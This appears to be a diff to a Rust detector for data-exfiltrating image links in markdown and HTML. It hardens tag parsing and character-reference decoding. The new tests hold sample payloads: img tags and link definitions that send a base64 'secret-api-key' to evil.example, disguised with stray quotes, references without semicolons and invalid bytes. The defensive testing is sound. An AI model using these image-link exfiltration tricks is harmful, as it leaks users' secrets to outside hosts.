@@ -121,7 +121,7 @@ impl Instance {
         url: &str,
         truncated: bool,
     ) {
-        let url = decode_refs(url);
+        let url = decode_refs(url, variant == "html_img");
         if suspicious(&url, &self.allow, truncated) {
             out.push(ModFinding {
                 variant: variant.to_owned(),
@@ -349,29 +349,57 @@ fn parse_inline(t: &[u8], open: usize) -> Option<(usize, usize, usize, bool)> {
     }
 }
 
+/// HTML tokenizer states inside a start tag (WHATWG 13.2.5), as far as they decide where the tag ends.
+#[derive(Clone, Copy)]
+enum TagState {
+    /// The tag name.
+    Name,
+    /// Before an attribute name (also after a quoted value and after `/`).
+    BeforeAttr,
+    /// An attribute name: `=` here starts its value; quotes are ordinary.
+    Attr,
+    /// Whitespace after an attribute name.
+    AfterAttr,
+    /// After `=`, before the value: only here does a quote open a quoted value.
+    BeforeValue,
+    /// A value quoted with this byte.
+    Quoted(u8),
+    /// An unquoted value: runs to whitespace or `>`; quotes and `=` are ordinary.
+    Unquoted,
+}
+
 /// The end (exclusive) of the HTML tag starting at `<` at `i`, honouring quoted attribute values. As in the
-/// HTML tokenizer, a quote opens a value only right after `=` (and optional whitespace); elsewhere it is an
-/// ordinary character. `None` when the text ends inside the tag.
+/// HTML tokenizer, a quote opens a value only right after an attribute name's `=` (and optional whitespace);
+/// in a tag or attribute name, an unquoted value, or a leading `=`, it is an ordinary character. `None` when
+/// the text ends inside the tag.
 fn tag_end(t: &[u8], i: usize) -> Option<usize> {
-    let mut quote = 0u8;
-    let mut after_eq = false;
+    let mut st = TagState::Name;
     let mut k = i + 1;
     while k < t.len() {
         let c = t[k];
-        if quote != 0 {
-            if c == quote {
-                quote = 0;
-            }
-        } else if after_eq && (c == b'"' || c == b'\'') {
-            quote = c;
-            after_eq = false;
-        } else if c == b'>' {
+        if c == b'>' && !matches!(st, TagState::Quoted(_)) {
             return Some(k + 1);
-        } else if c == b'=' {
-            after_eq = true;
-        } else if !is_ws(c) {
-            after_eq = false;
         }
+        st = match st {
+            TagState::Name | TagState::BeforeAttr if is_ws(c) || c == b'/' => TagState::BeforeAttr,
+            TagState::Name => TagState::Name,
+            // A `=` here starts an attribute name.
+            TagState::BeforeAttr => TagState::Attr,
+            TagState::Attr if is_ws(c) => TagState::AfterAttr,
+            TagState::Attr if c == b'/' => TagState::BeforeAttr,
+            TagState::Attr | TagState::AfterAttr if c == b'=' => TagState::BeforeValue,
+            TagState::Attr => TagState::Attr,
+            TagState::AfterAttr if is_ws(c) => TagState::AfterAttr,
+            TagState::AfterAttr if c == b'/' => TagState::BeforeAttr,
+            TagState::AfterAttr => TagState::Attr,
+            TagState::BeforeValue if is_ws(c) => TagState::BeforeValue,
+            TagState::BeforeValue if c == b'"' || c == b'\'' => TagState::Quoted(c),
+            TagState::BeforeValue => TagState::Unquoted,
+            TagState::Quoted(q) if c == q => TagState::BeforeAttr,
+            TagState::Quoted(q) => TagState::Quoted(q),
+            TagState::Unquoted if is_ws(c) => TagState::BeforeAttr,
+            TagState::Unquoted => TagState::Unquoted,
+        };
         k += 1;
     }
     None
@@ -385,6 +413,10 @@ fn img_src(attrs: &[u8]) -> Option<String> {
             p += 1;
         }
         let ns = p;
+        // A `=` that starts an attribute name is part of the name (HTML tokenizer).
+        if attrs.get(p) == Some(&b'=') {
+            p += 1;
+        }
         while p < attrs.len() && !is_ws(attrs[p]) && attrs[p] != b'=' && attrs[p] != b'/' {
             p += 1;
         }
@@ -417,7 +449,7 @@ fn img_src(attrs: &[u8]) -> Option<String> {
             None => return None,
         }
         if name.eq_ignore_ascii_case(b"src") {
-            return std::str::from_utf8(&attrs[vs..ve]).ok().map(str::to_owned);
+            return Some(utf8_prefix(&attrs[vs..ve]).to_owned());
         }
     }
     None
@@ -471,7 +503,9 @@ fn definitions(t: &[u8]) -> HashMap<String, String> {
             ue = k;
         }
         if ue > us {
-            if let Ok(u) = std::str::from_utf8(&line[us..ue]) {
+            // Taken up to its first invalid byte, like inline destinations.
+            let u = utf8_prefix(&line[us..ue]);
+            if !u.is_empty() {
                 m.entry(norm_label(&line[p + 1..j]))
                     .or_insert_with(|| u.to_owned());
             }
@@ -529,8 +563,9 @@ fn value_suspicious(v: &str) -> bool {
 }
 
 /// Decode HTML character references (`&#58;`, `&#x3a;`, `&amp;`, `&colon;`…), which browsers and CommonMark
-/// renderers decode in a URL before fetching it.
-fn decode_refs(s: &str) -> String {
+/// renderers decode in a URL before fetching it. `html`: the URL is an HTML attribute value, where a numeric
+/// reference needs no `;`.
+fn decode_refs(s: &str, html: bool) -> String {
     if !s.contains('&') {
         return s.to_owned();
     }
@@ -539,7 +574,7 @@ fn decode_refs(s: &str) -> String {
     while let Some(p) = rest.find('&') {
         out.push_str(&rest[..p]);
         rest = &rest[p..];
-        match char_ref(rest) {
+        match char_ref(rest, html) {
             Some((c, n)) => {
                 out.push(c);
                 rest = &rest[n..];
@@ -555,8 +590,34 @@ fn decode_refs(s: &str) -> String {
 }
 
 /// The character a `;`-terminated reference at the start of `s` (which starts with `&`) stands for, and the
-/// reference's length. Named references cover those that can spell or hide URL syntax.
-fn char_ref(s: &str) -> Option<(char, usize)> {
+/// reference's length. Named references cover those that can spell or hide URL syntax. With `html`, a numeric
+/// reference may also end at its first non-digit, as the HTML tokenizer reads attribute values.
+fn char_ref(s: &str, html: bool) -> Option<(char, usize)> {
+    if html {
+        if let Some(r) = s.strip_prefix("&#") {
+            let (hex, digits) = match r.strip_prefix(['x', 'X']) {
+                Some(h) => (true, h),
+                None => (false, r),
+            };
+            let n = digits
+                .bytes()
+                .take_while(|b| {
+                    if hex {
+                        b.is_ascii_hexdigit()
+                    } else {
+                        b.is_ascii_digit()
+                    }
+                })
+                .count();
+            if n == 0 {
+                return None;
+            }
+            let v = u32::from_str_radix(&digits[..n], if hex { 16 } else { 10 }).ok()?;
+            let c = char::from_u32(v)?;
+            let semi = usize::from(digits.as_bytes().get(n) == Some(&b';'));
+            return Some((c, s.len() - digits.len() + n + semi));
+        }
+    }
     let semi = s.bytes().take(34).position(|b| b == b';')?;
     let body = &s[1..semi];
     let c = if let Some(num) = body.strip_prefix('#') {
@@ -753,7 +814,7 @@ mod tests {
             run(&[], img.as_bytes()),
             vec![("image".to_owned(), 0, img.len())]
         );
-        assert_eq!(decode_refs("a&amp;b&#x3A;&bogus;&"), "a&b:&bogus;&");
+        assert_eq!(decode_refs("a&amp;b&#x3A;&bogus;&", false), "a&b:&bogus;&");
     }
 
     #[test]
@@ -765,5 +826,66 @@ mod tests {
         let refs: Vec<&str> = allow.iter().map(String::as_str).collect();
         assert!(run(&refs, img.as_bytes()).is_empty());
         assert!(parse_allow(&serde_json::json!({"allow_hosts": ["a?b"]})).is_err());
+    }
+
+    const B64: &str = "c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY";
+
+    #[test]
+    fn r1rev_quote_inside_an_unquoted_value_or_name_does_not_hide_img_tags() {
+        // A quote inside an unquoted value is an ordinary character: the tag ends at `>`, and the next
+        // tag is still read.
+        let first = format!("<img src=https://evil.example/p.png?d='{B64}{B64}>");
+        let second = format!("<img src=\"{DATA}\">");
+        let t = format!("{first} text {second}");
+        assert_eq!(
+            run(&[], t.as_bytes()),
+            vec![
+                ("html_img".to_owned(), 0, first.len()),
+                ("html_img".to_owned(), first.len() + 6, t.len()),
+            ]
+        );
+        // A quote after a second `=` in an unquoted value, or in an attribute name that starts with `=`.
+        for tag in [
+            format!("<img alt=a=\" src={DATA}>"),
+            format!("<img =' src={DATA}>"),
+        ] {
+            assert_eq!(
+                run(&[], tag.as_bytes()),
+                vec![("html_img".to_owned(), 0, tag.len())],
+                "{tag}"
+            );
+        }
+    }
+
+    #[test]
+    fn r1rev_numeric_references_without_semicolon_are_decoded_in_img_src() {
+        for src in [
+            format!("https&#58//evil.example/p.png?d={B64}"),
+            format!("https&#x3A//evil.example/p.png?d={B64}"),
+            format!("&#104ttps://evil.example/p.png?d={B64}"),
+        ] {
+            let tag = format!("<img src=\"{src}\">");
+            assert_eq!(
+                run(&[], tag.as_bytes()),
+                vec![("html_img".to_owned(), 0, tag.len())],
+                "{tag}"
+            );
+        }
+        assert_eq!(
+            decode_refs("https&#58//x&#x3A;y&#;", true),
+            "https://x:y&#;"
+        );
+        // Markdown destinations still need the `;` (CommonMark).
+        assert_eq!(decode_refs("https&#58//x", false), "https&#58//x");
+    }
+
+    #[test]
+    fn r1rev_invalid_byte_in_img_src_or_definition_keeps_the_url_before_it() {
+        let mut tag = format!("<img src=\"https://evil.example/p.png?d={B64}&n=caf").into_bytes();
+        tag.extend_from_slice(b"\xe9\">");
+        assert_eq!(run(&[], &tag), vec![("html_img".to_owned(), 0, tag.len())]);
+        let mut t = format!("![c][1]\n[1]: https://evil.example/c.png?d={B64}").into_bytes();
+        t.extend_from_slice(b"\xe9\n");
+        assert_eq!(run(&[], &t), vec![("image".to_owned(), 0, 7)]);
     }
 }
